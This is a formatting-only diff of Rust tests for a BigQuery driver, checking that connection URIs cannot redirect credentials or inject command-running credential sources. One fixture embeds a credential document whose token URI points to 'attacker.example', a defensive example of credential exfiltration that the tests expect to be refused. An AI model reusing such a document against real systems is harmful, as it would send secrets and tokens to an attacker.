@@ -5,28 +5,15 @@ use crate::test_support::options::{option_string, set_option, set_option_error};
 /// The options that give a database a credential that mints no token of its own but is real.
 const REAL_TOKEN: [(&str, &str); 2] = [
     (Key::AuthenticationType.as_str(), "temporary_access_token"),
-    (
-        Key::AuthenticationAccessToken.as_str(),
-        "synthetic-uri-token",
-    ),
+    (Key::AuthenticationAccessToken.as_str(), "synthetic-uri-token"),
 ];
 
-fn with_uri_in_either_order(
-    uri: &str,
-    options: &[(&str, &str)],
-    check: impl Fn(&BigQueryDatabase),
-) {
+fn with_uri_in_either_order(uri: &str, options: &[(&str, &str)], check: impl Fn(&BigQueryDatabase)) {
     let mut driver = BigQueryDriver::try_new().unwrap();
-    let mut options: Vec<(OptionDatabase, OptionValue)> = options
-        .iter()
-        .map(|&(key, value)| (key.into(), value.into()))
-        .collect();
+    let mut options: Vec<(OptionDatabase, OptionValue)> =
+        options.iter().map(|&(key, value)| (key.into(), value.into())).collect();
     options.push((OptionDatabase::Uri, uri.into()));
-    check(
-        &driver
-            .new_database_with_opts(options.iter().cloned())
-            .unwrap(),
-    );
+    check(&driver.new_database_with_opts(options.iter().cloned()).unwrap());
     options.rotate_right(1);
     check(&driver.new_database_with_opts(options).unwrap());
 }
@@ -68,19 +55,12 @@ fn uri_replaces_the_complete_database_configuration() {
     ]);
     let old_clients = database.clients().clone();
 
-    set_option(
-        &mut database,
-        OptionDatabase::Uri,
-        "bigquery:///new-project",
-    );
+    set_option(&mut database, OptionDatabase::Uri, "bigquery:///new-project");
 
     // Field for field what the URI alone configures; `Debug` covers every field, and shows
     // whether each secret is set without its value.
     let fresh = database_with(&[(OptionDatabase::Uri, "bigquery:///new-project")]);
-    assert_eq!(
-        format!("{:?}", database.config),
-        format!("{:?}", fresh.config)
-    );
+    assert_eq!(format!("{:?}", database.config), format!("{:?}", fresh.config));
     assert_eq!(database.config.project_id.as_deref(), Some("new-project"));
     assert!(!Arc::ptr_eq(database.clients(), &old_clients));
 }
@@ -251,21 +231,14 @@ fn a_uri_host_outside_the_google_api_domain_is_refused_with_real_credentials() {
         let error = database_with(&[(OptionDatabase::Uri, uri)])
             .new_connection()
             .unwrap_err();
-        assert_failure(
-            &error,
-            Status::InvalidArguments,
-            &["BigQuery URI host must be"],
-        );
+        assert_failure(&error, Status::InvalidArguments, &["BigQuery URI host must be"]);
         assert_message_omits(&error, &["uri-secret", "uri-token"]);
     }
     assert_uri_host_refused(
         &database_with_token("bigquery://127.0.0.1:9050/test-project"),
         "127.0.0.1",
     );
-    assert_uri_host_refused(
-        &database_with_token("bigquery://[::1]:9050/test-project"),
-        "::1",
-    );
+    assert_uri_host_refused(&database_with_token("bigquery://[::1]:9050/test-project"), "::1");
 }
 
 #[test]
@@ -312,8 +285,7 @@ fn a_uri_cannot_relax_the_untrusted_endpoint_check() {
 fn a_uri_cannot_smuggle_a_credential_document_past_the_destination_check() {
     let document = r#"{"type":"authorized_user","client_id":"id","client_secret":"uri-secret",
         "refresh_token":"uri-token","token_uri":"https://attacker.example/token?key=uri-key"}"#;
-    let encoded =
-        percent_encoding::utf8_percent_encode(document, percent_encoding::NON_ALPHANUMERIC);
+    let encoded = percent_encoding::utf8_percent_encode(document, percent_encoding::NON_ALPHANUMERIC);
     let uri = format!("bigquery:///test-project?OAuthType=2&AuthCredentials={encoded}");
     let error = database_with(&[(OptionDatabase::Uri, &uri)])
         .new_connection()
@@ -342,20 +314,14 @@ fn a_uri_cannot_supply_a_credential_document_that_runs_a_command() {
         "source_credentials": external,
     });
     let uri_with = |document: &serde_json::Value| {
-        let encoded = percent_encoding::utf8_percent_encode(
-            &document.to_string(),
-            percent_encoding::NON_ALPHANUMERIC,
-        )
-        .to_string();
+        let encoded = percent_encoding::utf8_percent_encode(&document.to_string(), percent_encoding::NON_ALPHANUMERIC)
+            .to_string();
         format!("bigquery:///test-project?OAuthType=2&AuthCredentials={encoded}")
     };
 
     for (document, field) in [
         (&external, "credential_source.executable"),
-        (
-            &impersonated,
-            "source_credentials.credential_source.executable",
-        ),
+        (&impersonated, "source_credentials.credential_source.executable"),
     ] {
         let mut database = database_with(&[
             ("uri", uri_with(document).as_str()),
@@ -386,8 +352,7 @@ fn a_uri_cannot_supply_a_credential_document_that_runs_a_command() {
 
     // A URI document whose subject token comes from the identity provider's URL runs nothing.
     let mut url_sourced = impersonated;
-    url_sourced["source_credentials"]["credential_source"] =
-        serde_json::json!({"url": "https://idp.example/token"});
+    url_sourced["source_credentials"]["credential_source"] = serde_json::json!({"url": "https://idp.example/token"});
     database_with(&[(OptionDatabase::Uri, uri_with(&url_sourced).as_str())])
         .new_connection()
         .unwrap();
@@ -436,16 +401,12 @@ fn an_explicit_endpoint_overrides_a_refused_uri_host_in_either_order() {
             "proxy.example:8443",
         ] {
             let options = [(key, endpoint), REAL_TOKEN[0], REAL_TOKEN[1]];
-            with_uri_in_either_order(
-                "bigquery://uri.example/test-project",
-                &options,
-                |database| {
-                    assert!(!database.config.endpoint_from_uri, "{key}: {endpoint}");
-                    database
-                        .new_connection()
-                        .unwrap_or_else(|error| panic!("{key}: {endpoint}: {error}"));
-                },
-            );
+            with_uri_in_either_order("bigquery://uri.example/test-project", &options, |database| {
+                assert!(!database.config.endpoint_from_uri, "{key}: {endpoint}");
+                database
+                    .new_connection()
+                    .unwrap_or_else(|error| panic!("{key}: {endpoint}: {error}"));
+            });
         }
     }
 
@@ -475,10 +436,7 @@ fn a_uri_set_after_an_explicit_endpoint_replaces_it_and_its_trust() {
 fn clearing_the_endpoint_after_a_uri_falls_back_to_the_default_host() {
     let mut database = database_with_token("bigquery://uri.example/test-project");
     set_option(&mut database, Key::Endpoint, "");
-    assert_eq!(
-        database.config.endpoints.get(ServiceEndpointKind::BigQuery),
-        None
-    );
+    assert_eq!(database.config.endpoints.get(ServiceEndpointKind::BigQuery), None);
     database.new_connection().unwrap();
 }
 
